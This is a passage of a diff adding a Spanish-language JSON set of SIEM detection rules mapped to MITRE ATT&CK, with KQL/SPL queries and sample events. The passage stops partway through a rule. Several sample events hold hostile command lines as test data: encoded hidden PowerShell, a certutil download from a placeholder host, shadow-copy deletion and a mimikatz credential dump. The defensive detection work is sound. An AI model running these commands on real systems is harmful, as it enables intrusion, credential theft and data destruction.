@@ -1,0 +1,4158 @@
+{
+  "schema_version": "1.0",
+  "origin": "Reglas originales de SOC Lens, escritas desde las técnicas de MITRE ATT&CK. No copian consultas de otros proveedores.",
+  "rules": [
+    {
+      "id": "SL-ATT-001",
+      "title": "Adivinanza de contraseña: fallos repetidos de una cuenta desde una IP",
+      "technique_ids": [
+        "T1110.001"
+      ],
+      "tactic": "credential-access",
+      "severity": "High",
+      "description": "Varios fallos de inicio de sesión de la misma cuenta desde la misma IP en una ventana corta.",
+      "fields": [
+        "ts",
+        "user",
+        "ip",
+        "eid",
+        "status"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "eid",
+            "op": "in",
+            "value": [
+              "4625"
+            ]
+          }
+        ],
+        "group_by": [
+          "user",
+          "ip"
+        ],
+        "window_min": 10,
+        "min_count": 5
+      },
+      "false_positives": "Usuario que escribe mal la contraseña varias veces; cuentas de servicio con contraseña caducada.",
+      "investigation": "Revisar si el fallo termina en un inicio exitoso posterior y si la IP es externa.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:02:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:03:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:04:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:20:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:40:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "language_neutral": true,
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where EventID in (4625)\n| summarize Count = count(), First = min(TimeGenerated) by Account, IpAddress, bin(TimeGenerated, 10m)\n| where Count >= 5",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search (EventCode=\"4625\")\n| bin _time span=10m\n| stats count by Account_Name Source_Network_Address _time\n| where count >= 5",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-002",
+      "title": "Pulverización de contraseñas: un origen falla con muchas cuentas distintas",
+      "technique_ids": [
+        "T1110.003"
+      ],
+      "tactic": "credential-access",
+      "severity": "High",
+      "description": "Una misma IP falla al autenticar con muchas cuentas distintas en poco tiempo.",
+      "fields": [
+        "ts",
+        "user",
+        "ip",
+        "eid",
+        "status"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "eid",
+            "op": "in",
+            "value": [
+              "4625"
+            ]
+          }
+        ],
+        "group_by": [
+          "ip"
+        ],
+        "window_min": 15,
+        "min_count": 10,
+        "distinct_field": "user",
+        "min_distinct": 10
+      },
+      "false_positives": "Escaneos autorizados, sincronización de directorios con un origen mal configurado.",
+      "investigation": "Listar las cuentas afectadas y comprobar si alguna tuvo inicio exitoso desde la misma IP.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "user0",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "user1",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:02:00Z",
+            "user": "user2",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:03:00Z",
+            "user": "user3",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:04:00Z",
+            "user": "user4",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:05:00Z",
+            "user": "user5",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:06:00Z",
+            "user": "user6",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:07:00Z",
+            "user": "user7",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:08:00Z",
+            "user": "user8",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:09:00Z",
+            "user": "user9",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "user0",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "user1",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:02:00Z",
+            "user": "user2",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:03:00Z",
+            "user": "user3",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:04:00Z",
+            "user": "user4",
+            "ip": "198.51.100.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4625",
+            "action": "Inicio de sesión",
+            "status": "Failure",
+            "proc": "",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "language_neutral": true,
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where EventID in (4625)\n| summarize Count = count(), Distinct = dcount(Account), First = min(TimeGenerated) by IpAddress, bin(TimeGenerated, 15m)\n| where Count >= 10 and Distinct >= 10",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search (EventCode=\"4625\")\n| bin _time span=15m\n| stats count dc(Account_Name) AS distinct by Source_Network_Address _time\n| where count >= 10 AND distinct >= 10",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-003",
+      "title": "Inicio de sesión válido desde una IP externa",
+      "technique_ids": [
+        "T1078"
+      ],
+      "tactic": "initial-access",
+      "severity": "Medium",
+      "description": "Inicio exitoso de red o remoto de una cuenta desde una IP pública.",
+      "fields": [
+        "ts",
+        "user",
+        "ip",
+        "eid",
+        "status",
+        "logon"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "eid",
+            "op": "eq",
+            "value": "4624"
+          },
+          {
+            "field": "logon",
+            "op": "in",
+            "value": [
+              "3",
+              "10"
+            ]
+          },
+          {
+            "field": "ip",
+            "op": "external_ip"
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Teletrabajo con VPN que sale por IP pública; proveedores externos autorizados.",
+      "investigation": "Confirmar con el usuario la ubicación y el equipo; revisar los inicios previos de la cuenta.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "203.0.113.7",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "10"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.1.1.1",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "10"
+          },
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "203.0.113.7",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "5"
+          }
+        ]
+      },
+      "origin": "original",
+      "language_neutral": true,
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where EventID == \"4624\"\n| where LogonType in (3, 10)\n| where not(ipv4_is_private(IpAddress))\n| project TimeGenerated, Account, IpAddress",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search EventCode=\"4624\"\n| search (Logon_Type=\"3\" OR Logon_Type=\"10\")\n| search NOT cidrmatch(\"10.0.0.0/8\", Source_Network_Address) AND NOT cidrmatch(\"172.16.0.0/12\", Source_Network_Address) AND NOT cidrmatch(\"192.168.0.0/16\", Source_Network_Address) AND NOT cidrmatch(\"127.0.0.0/8\", Source_Network_Address)\n| table _time Account_Name Source_Network_Address",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-004",
+      "title": "Movimiento lateral por RDP: una cuenta entra a varios equipos",
+      "technique_ids": [
+        "T1021.001"
+      ],
+      "tactic": "lateral-movement",
+      "severity": "High",
+      "description": "La misma cuenta inicia sesión por RDP en varios equipos distintos en una hora.",
+      "fields": [
+        "ts",
+        "user",
+        "dest",
+        "eid",
+        "logon",
+        "status"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "eid",
+            "op": "eq",
+            "value": "4624"
+          },
+          {
+            "field": "logon",
+            "op": "eq",
+            "value": "10"
+          }
+        ],
+        "group_by": [
+          "user"
+        ],
+        "window_min": 60,
+        "min_count": 3,
+        "distinct_field": "dest",
+        "min_distinct": 3
+      },
+      "false_positives": "Administradores que mantienen varias sesiones de salto autorizadas.",
+      "investigation": "Verificar si la cuenta es de administración y si los destinos son servidores esperados.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "SRV-0",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "10"
+          },
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "SRV-1",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "10"
+          },
+          {
+            "ts": "2026-12-07T10:02:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "SRV-2",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "10"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "SRV-1",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "10"
+          },
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "SRV-1",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "10"
+          },
+          {
+            "ts": "2026-12-07T10:02:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "SRV-1",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "10"
+          }
+        ]
+      },
+      "origin": "original",
+      "language_neutral": true,
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where EventID == \"4624\"\n| where LogonType == \"10\"\n| summarize Count = count(), Distinct = dcount(Computer), First = min(TimeGenerated) by Account, bin(TimeGenerated, 60m)\n| where Count >= 3 and Distinct >= 3",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search EventCode=\"4624\"\n| search Logon_Type=\"10\"\n| bin _time span=60m\n| stats count dc(ComputerName) AS distinct by Account_Name _time\n| where count >= 3 AND distinct >= 3",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-005",
+      "title": "PowerShell con comando codificado",
+      "technique_ids": [
+        "T1059.001"
+      ],
+      "tactic": "execution",
+      "severity": "High",
+      "description": "PowerShell ejecutado con argumentos codificados, usado para ocultar el comando real.",
+      "fields": [
+        "ts",
+        "host",
+        "eid",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "contains",
+            "value": "powershell"
+          },
+          {
+            "field": "proc",
+            "op": "any_contains",
+            "value": [
+              "-enc",
+              "-encodedcommand"
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Herramientas de administración y despliegue que codifican scripts.",
+      "investigation": "Decodificar el argumento y revisar el proceso padre y las descargas posteriores.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "powershell.exe -nop -w hidden -enc SQBFAFgA",
+            "logon": "3"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "powershell.exe Get-Service",
+            "logon": "3"
+          }
+        ]
+      },
+      "origin": "original",
+      "language_neutral": true,
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where CommandLine contains \"powershell\"\n| where (CommandLine contains \"-enc\" or CommandLine contains \"-encodedcommand\")\n| project TimeGenerated, Computer, CommandLine",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search Process_Command_Line=\"*powershell*\"\n| search (Process_Command_Line=\"*-enc*\" OR Process_Command_Line=\"*-encodedcommand*\")\n| table _time ComputerName Process_Command_Line",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-006",
+      "title": "Descarga de herramienta con certutil",
+      "technique_ids": [
+        "T1105"
+      ],
+      "tactic": "command-and-control",
+      "severity": "High",
+      "description": "certutil usado con la opción de caché de URL para descargar archivos.",
+      "fields": [
+        "ts",
+        "host",
+        "eid",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "contains",
+            "value": "certutil"
+          },
+          {
+            "field": "proc",
+            "op": "contains",
+            "value": "urlcache"
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Instalaciones o scripts administrativos que usan certutil para descargar certificados.",
+      "investigation": "Revisar la URL destino, el archivo descargado y si se ejecutó después.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "certutil -urlcache -split -f http://files.example/b.exe b.exe",
+            "logon": "3"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "certutil -hashfile b.exe SHA256",
+            "logon": "3"
+          }
+        ]
+      },
+      "origin": "original",
+      "language_neutral": true,
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where CommandLine contains \"certutil\"\n| where CommandLine contains \"urlcache\"\n| project TimeGenerated, Computer, CommandLine",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search Process_Command_Line=\"*certutil*\"\n| search Process_Command_Line=\"*urlcache*\"\n| table _time ComputerName Process_Command_Line",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-007",
+      "title": "Borrado de copias de sombra del sistema",
+      "technique_ids": [
+        "T1490"
+      ],
+      "tactic": "impact",
+      "severity": "Critical",
+      "description": "vssadmin usado para eliminar las copias de sombra, lo que impide la recuperación.",
+      "fields": [
+        "ts",
+        "host",
+        "eid",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "contains",
+            "value": "vssadmin"
+          },
+          {
+            "field": "proc",
+            "op": "contains",
+            "value": "delete shadows"
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Muy poco frecuente fuera de tareas de mantenimiento planificadas.",
+      "investigation": "Aislar el equipo y revisar si hubo cifrado de archivos en el mismo periodo.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "vssadmin delete shadows /all /quiet",
+            "logon": "3"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "vssadmin list shadows",
+            "logon": "3"
+          }
+        ]
+      },
+      "origin": "original",
+      "language_neutral": true,
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where CommandLine contains \"vssadmin\"\n| where CommandLine contains \"delete shadows\"\n| project TimeGenerated, Computer, CommandLine",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search Process_Command_Line=\"*vssadmin*\"\n| search Process_Command_Line=\"*delete shadows*\"\n| table _time ComputerName Process_Command_Line",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-008",
+      "title": "Cuenta añadida a un grupo de seguridad",
+      "technique_ids": [
+        "T1098"
+      ],
+      "tactic": "persistence",
+      "severity": "High",
+      "description": "Una cuenta se agrega a un grupo de seguridad (global, local o universal).",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "eid",
+        "action"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "eid",
+            "op": "in",
+            "value": [
+              "4728",
+              "4732",
+              "4756"
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Altas legítimas de personal y gestión de grupos por parte de TI.",
+      "investigation": "Confirmar con la solicitud de cambio quién agregó la cuenta y a qué grupo.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4728",
+            "action": "Miembro agregado a grupo de seguridad",
+            "status": "Success",
+            "proc": "",
+            "logon": "3"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "3"
+          }
+        ]
+      },
+      "origin": "original",
+      "language_neutral": true,
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where EventID in (4728, 4732, 4756)\n| project TimeGenerated, Account, Computer",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search (EventCode=\"4728\" OR EventCode=\"4732\" OR EventCode=\"4756\")\n| table _time Account_Name ComputerName",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-009",
+      "title": "Tarea programada creada",
+      "technique_ids": [
+        "T1053.005"
+      ],
+      "tactic": "persistence",
+      "severity": "Medium",
+      "description": "Se crea una tarea programada, un mecanismo común para persistencia.",
+      "fields": [
+        "ts",
+        "host",
+        "eid",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "eid",
+            "op": "eq",
+            "value": "4698"
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Instaladores de software y herramientas de mantenimiento.",
+      "investigation": "Revisar la acción de la tarea, el usuario y la ruta del ejecutable.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4698",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "3"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "3"
+          }
+        ]
+      },
+      "origin": "original",
+      "language_neutral": true,
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where EventID == \"4698\"\n| project TimeGenerated, Computer, CommandLine",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search EventCode=\"4698\"\n| table _time ComputerName Process_Command_Line",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-010",
+      "title": "Herramienta de volcado de credenciales",
+      "technique_ids": [
+        "T1003.001"
+      ],
+      "tactic": "credential-access",
+      "severity": "Critical",
+      "description": "Argumentos típicos de herramientas de volcado de credenciales de LSASS.",
+      "fields": [
+        "ts",
+        "host",
+        "eid",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "any_contains",
+            "value": [
+              "mimikatz",
+              "sekurlsa"
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Pruebas de penetración autorizadas con las mismas herramientas.",
+      "investigation": "Tratar el equipo como comprometido; revisar cuentas expuestas y rotar credenciales.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "mimikatz.exe \"sekurlsa::logonpasswords\"",
+            "logon": "3"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "notepad.exe report.txt",
+            "logon": "3"
+          }
+        ]
+      },
+      "origin": "original",
+      "language_neutral": true,
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where (CommandLine contains \"mimikatz\" or CommandLine contains \"sekurlsa\")\n| project TimeGenerated, Computer, CommandLine",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search (Process_Command_Line=\"*mimikatz*\" OR Process_Command_Line=\"*sekurlsa*\")\n| table _time ComputerName Process_Command_Line",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-011",
+      "title": "Registro de eventos de Windows borrado",
+      "technique_ids": [
+        "T1685.005"
+      ],
+      "tactic": "defense-impairment",
+      "severity": "High",
+      "description": "El registro de seguridad fue borrado (evento 1102).",
+      "fields": [
+        "ts",
+        "host",
+        "eid",
+        "user"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "eid",
+            "op": "eq",
+            "value": "1102"
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Mantenimiento planificado del registro; muy raro fuera de eso.",
+      "investigation": "Identificar quién borró el registro y qué eventos se perdieron antes.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "1102",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "3"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4624",
+            "action": "Inicio de sesión",
+            "status": "Success",
+            "proc": "",
+            "logon": "3"
+          }
+        ]
+      },
+      "origin": "original",
+      "language_neutral": true,
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where EventID == \"1102\"\n| project TimeGenerated, Account, Computer",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search EventCode=\"1102\"\n| table _time Account_Name ComputerName",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-012",
+      "title": "Protección en tiempo real de Defender desactivada",
+      "technique_ids": [
+        "T1685"
+      ],
+      "tactic": "defense-impairment",
+      "severity": "Critical",
+      "description": "PowerShell desactiva la monitorización en tiempo real del antivirus.",
+      "fields": [
+        "ts",
+        "host",
